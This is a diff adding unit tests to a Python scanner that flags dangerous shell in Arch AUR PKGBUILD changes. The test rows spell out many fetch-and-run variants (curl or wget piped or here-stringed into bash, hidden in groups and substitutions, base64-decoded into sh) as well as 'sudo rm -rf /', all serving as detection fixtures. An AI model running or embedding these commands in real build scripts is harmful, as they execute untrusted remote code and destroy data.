@@ -12,8 +12,10 @@ from aur_diff_sentinel.rules import RULES
 from aur_diff_sentinel.scanner import scan_diff_text, scan_text
 from aur_diff_sentinel.shell_analysis import (
     COMMAND_START,
+    _scan_shell_parts,
     _strip_command_prefix,
     command_prefix_length,
+    pipeline_feeds,
     shell_commands,
     tokens_from_shell_segment,
 )
@@ -39,8 +41,55 @@ PLAN_ROWS: list[tuple[str, str | None, set[str], set[str]]] = [
     (f"build() {{ curl -s {URL} | bash; }}", None, CURL_BASH, set()),
 ]
 
+# Plan rows 10, 12-14 (group pipelines, ``|&``, pipelines in substitutions, here-strings).
+A2_ROWS: list[tuple[str, str | None, set[str], set[str]]] = [
+    (f"{{ curl -s {URL}; }} | bash", "build", CURL_BASH, set()),
+    (f"curl -s {URL} |& bash", "build", CURL_BASH, set()),
+    (f"x=$(curl -s {URL} | bash)", "build", CURL_BASH, set()),
+    (f'bash <<< "$(curl -s {URL})"', "build", CURL_BASH, set()),
+]
+
 POSITIVE_ROWS: list[tuple[str, str | None, set[str], set[str]]] = [
     *PLAN_ROWS,
+    *A2_ROWS,
+    # Groups as producers or consumers, nested, with a glued closing paren.
+    (f"(curl -s {URL} | bash)", "build", CURL_BASH, set()),
+    ("(curl) | bash", "build", {"curl-pipe-shell"}, set()),
+    (f"{{ echo x; curl -s {URL}; }} | bash", "build", CURL_BASH, set()),
+    (f"( cd /tmp && curl -s {URL} ) | bash", "build", CURL_BASH, set()),
+    (f"{{ {{ curl -s {URL}; }}; }} | bash", "build", CURL_BASH, set()),
+    (f"curl -s {URL} | {{ cat; }} | bash", "build", CURL_BASH, set()),
+    (f"curl -s {URL} | {{ bash; }}", "build", CURL_BASH, set()),
+    (f"{{ curl -s {URL} | tee /dev/null; }} | bash", "build", CURL_BASH, set()),
+    (f"wget -qO- {URL} |& sh", "build", {"curl-pipe-shell"}, set()),
+    (f"curl -s {URL} | tee out |& bash", "build", CURL_BASH, set()),
+    (f'echo "$(curl -s {URL} | bash)"', "build", CURL_BASH, set()),
+    (f'if true; then x=$(curl -s {URL} | bash); fi', "build", CURL_BASH, set()),
+    # A paren or brace that does not pair up never hides the words after it (the flat
+    # reading stays): an unclosed substitution on a multi-line command, parens in
+    # parameter expansions and bracket expressions, braces used as plain arguments.
+    (f"x=$(cd src; curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"x=$( curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"diff <(a ; curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"x=(a; curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"x=${{y/(/}}; curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"echo ${{x%%(*}}; curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"echo ${{x:-(}}; curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"[[ $x =~ [(] ]] && curl -s {URL} | bash", "build", CURL_BASH, set()),
+    (f"if [[ $a == *[(]* ]]; then curl -s {URL} | bash; fi", "build", CURL_BASH, set()),
+    (f"( curl -s {URL} ${{y#)}} ) | bash", "build", CURL_BASH, set()),
+    (f"curl -s {URL} }} {{ | bash", "build", CURL_BASH, set()),
+    # A closing paren glued to a word that is not the command name.
+    ("(echo ZWNobyBoaQ== | base64 -d) | sh", "build", {"decoded-pipe-shell"}, set()),
+    ("(echo ZWNobyBoaQ== | base64 -d)|sh", "build", {"decoded-pipe-shell"}, set()),
+    # Here-strings give the substitution's output to the shell as its script.
+    (f'bash -s -- "it\'s" <<< "$(curl -s {URL})"', "build", CURL_BASH, set()),
+    (f"bash -s -- 'a\"b' <<< \"$(curl -s {URL})\"", "build", CURL_BASH, set()),
+    (f'bash<<<"$(curl -s {URL})"', "build", CURL_BASH, set()),
+    (f"bash <<< $(curl -s {URL})", "build", CURL_BASH, set()),
+    (f'sudo bash <<< "$(curl -s {URL})"', "build", CURL_BASH, set()),
+    ('bash <<< "$(echo ZWNobyBoaQ== | base64 -d)"', "build", {"decoded-pipe-shell"}, set()),
+    ("(echo ZWNobyBoaQ==) | base64 -d | sh", "build", {"decoded-pipe-shell"}, set()),
     # Other reserved words and ``time -p``.
     (f"time -p curl -s {URL} | bash", "build", CURL_BASH, set()),
     ("while true; do sudo reboot; done", "build", {"privilege-command"}, set()),
@@ -85,6 +134,20 @@ FALSE_POSITIVE_ROWS: list[tuple[str, str | None, set[str]]] = [
     (f'if true; then bash ./configure --v "$(curl -s {URL})"; fi', "build", {"curl-pipe-shell"}),
     (f'if true; then echo "$(curl -s {URL})"; fi', "build", {"curl-pipe-shell"}),
     # Words that only look like a prefix because they sit in an array or a description.
+    ("{ make; } | tee log", "build", {"curl-pipe-shell"}),
+    ("(cd src && make) | tee log", "build", {"curl-pipe-shell"}),
+    (f"curl -s {URL} |& tee log", "build", {"curl-pipe-shell"}),
+    (f"{{ curl -s {URL}; bash; }} | tee log", "build", {"curl-pipe-shell"}),
+    (f"{{ curl -s {URL}; }} | tee log; bash", "build", {"curl-pipe-shell"}),
+    (f"( curl -s {URL} ) ; bash | tee log", "build", {"curl-pipe-shell"}),
+    ("x=$(curl -s https://api.example.org | jq -r .tag)", "build", {"curl-pipe-shell"}),
+    ('cat <<< "$(curl -s https://api.example.org)"', "build", {"curl-pipe-shell"}),
+    (f'echo "<<< $(curl -s {URL})"', "build", {"curl-pipe-shell"}),
+    (f'bash <<< "x $(curl -s {URL})"', "build", {"curl-pipe-shell"}),
+    (f'bash -c "echo <<< $(curl -s {URL})"', "build", {"curl-pipe-shell"}),
+    (f"curl) foo | sh ;;", "build", {"curl-pipe-shell"}),
+    (f"echo $(curl -s {URL}) | tee log", "build", {"curl-pipe-shell"}),
+    (f"x=$(curl -s {URL}); echo $x | tee log", "build", {"curl-pipe-shell"}),
     ("depends=(sudo git)", None, {"privilege-command"}),
     ('pkgdesc="GUI (sudo required)"', None, {"privilege-command"}),
     ('pkgdesc="Check then sudo later"', None, {"privilege-command"}),
@@ -114,7 +177,7 @@ class CommandPositionTests(unittest.TestCase):
                 self.assertFalse(forbidden & rule_ids(_text(line, function)))
 
     def test_added_lines_in_a_diff_are_detected(self) -> None:
-        rows = [row for row in PLAN_ROWS if row[1] == "build"]
+        rows = [row for row in (*PLAN_ROWS, *A2_ROWS) if row[1] == "build"]
         for line, _function, expected, _forbidden in rows:
             diff = (
                 "--- a/PKGBUILD\n+++ b/PKGBUILD\n@@ -1,3 +1,4 @@\n"
@@ -158,10 +221,11 @@ class CommandPositionUpdateTests(TempRootTestCase):
         )
         return {finding.rule_id for review in result.reviews for finding in review.findings}
 
-    def test_update_review_detects_commands_after_reserved_words(self) -> None:
+    def test_update_review_detects_commands_at_command_positions(self) -> None:
         for line, expected in (
             ("if true; then sudo rm -rf /; fi", {"privilege-command"}),
             (f"for i in 1; do curl -s {URL} | bash; done", CURL_BASH),
+            *((row[0], row[2]) for row in A2_ROWS),
         ):
             with self.subTest(line=line):
                 self.assertLessEqual(expected, self._review(line))
@@ -183,6 +247,7 @@ class StripCommandPrefixTests(unittest.TestCase):
             ("{ curl x", ["curl", "x"]),
             ("( curl x", ["curl", "x"]),
             ("(curl x", ["curl", "x"]),
+            ("(curl)", ["curl"]),
             ("(sudo bash -c y", ["bash", "-c", "y"]),
             ("build() { curl x", ["curl", "x"]),
             ("build(){ curl x", ["curl", "x"]),
@@ -238,6 +303,56 @@ class StripCommandPrefixTests(unittest.TestCase):
         )
 
 
+class PipelineStructureTests(unittest.TestCase):
+    def test_parts_record_unquoted_group_markers(self) -> None:
+        for content, expected in (
+            ("(a) | b", ["G)", ""]),
+            ("{ a; } | b", ["{", "}", ""]),
+            ("x=$(a | b)", ["O", ")"]),
+            ("build () { a; }", ["O){", "}"]),
+            ("echo ${x} {a,b}", [""]),
+            ('echo "( ) { }" \\( \\)', [""]),
+            ("a |& b", ["", ""]),
+            ("a || b && c", ["", "", ""]),
+        ):
+            with self.subTest(content=content):
+                self.assertEqual(expected, [part.events for part in _scan_shell_parts(content)])
+
+    def test_pipe_and_stderr_pipe_are_the_same_stage_separator(self) -> None:
+        self.assertEqual(["|&", None], [part.operator for part in _scan_shell_parts("a |& b")])
+
+    def test_stages_not_commands_decide_the_match(self) -> None:
+        producer = lambda tokens: tokens[0] == "curl"  # noqa: E731
+        consumer = lambda tokens: tokens[0] == "bash"  # noqa: E731
+        for content, expected in (
+            ("curl x | bash", True),
+            ("curl x |& bash", True),
+            ("bash | curl x", False),
+            ("curl x; bash", False),
+            ("curl x && bash", False),
+            ("{ curl x; } | bash", True),
+            ("{ curl x; } ; bash", False),
+            ("{ curl x; bash; } | cat", False),
+            ("( curl x | bash )", True),
+            ("(curl x | bash) | cat", True),
+            ("curl x | { cat; } | bash", True),
+            ("x=$(curl y | bash)", True),
+            ("echo $(curl y) | bash", False),
+            ("{ curl x; ", False),  # unbalanced groups keep the flat reading
+            ("curl x; } | bash", False),
+            ("bash -c 'curl x | bash'", True),
+        ):
+            with self.subTest(content=content):
+                self.assertEqual(expected, pipeline_feeds(content, producer, consumer))
+
+    def test_deep_nesting_does_not_recurse(self) -> None:
+        producer = lambda tokens: tokens[0] == "curl"  # noqa: E731
+        consumer = lambda tokens: tokens[0] == "bash"  # noqa: E731
+        depth = 20_000
+        self.assertTrue(pipeline_feeds("( " * depth + "curl x" + " )" * depth + " | bash", producer, consumer))
+        self.assertTrue(pipeline_feeds("{ " * depth + "curl x;" + " }" * depth + " | bash", producer, consumer))
+
+
 class CommandStartPerformanceTests(unittest.TestCase):
     """Hostile single lines must be handled in (near) linear time.
 
@@ -268,6 +383,28 @@ class CommandStartPerformanceTests(unittest.TestCase):
                 _strip_command_prefix(tokens)
                 self.assertLess(time.perf_counter() - start, self.BOUND_SECONDS)
 
+    def test_group_and_pipe_chains_are_linear(self) -> None:
+        def producer(tokens: list[str]) -> bool:
+            return tokens[0] == "curl"
+
+        def consumer(tokens: list[str]) -> bool:
+            return tokens[0] == "bash"
+
+        for line in (
+            "(" * 200_000 + "curl|bash",
+            "( " * 250_000 + "curl | bash",
+            "{ " * 100_000 + "curl | bash",
+            "(curl|" * 50_000 + "bash" + ")" * 50_000,
+            "{ a; } | " * 50_000 + "bash",
+            "curl |& " * 100_000 + "bash",
+            "$(" * 100_000 + "curl|bash",
+            "(" + " " * 200_000 + "x",
+        ):
+            with self.subTest(prefix=line[:8]):
+                start = time.perf_counter()
+                pipeline_feeds(line, producer, consumer)
+                self.assertLess(time.perf_counter() - start, self.BOUND_SECONDS)
+
     def test_hostile_lines_still_scan(self) -> None:
         for line in (
             "function a" + " " * 20_000 + "x",
@@ -275,6 +412,9 @@ class CommandStartPerformanceTests(unittest.TestCase):
             "if " * 10_000 + "x",
             "(" * 10_000 + "x",
             "{ " * 10_000 + "x",
+            "(" * 10_000 + "curl|bash",
+            "{ a; } | " * 5_000 + "bash",
+            "curl |& " * 10_000 + "bash",
         ):
             with self.subTest(prefix=line[:8]):
                 scan_text(f"build() {{\n  {line}\n}}\n")
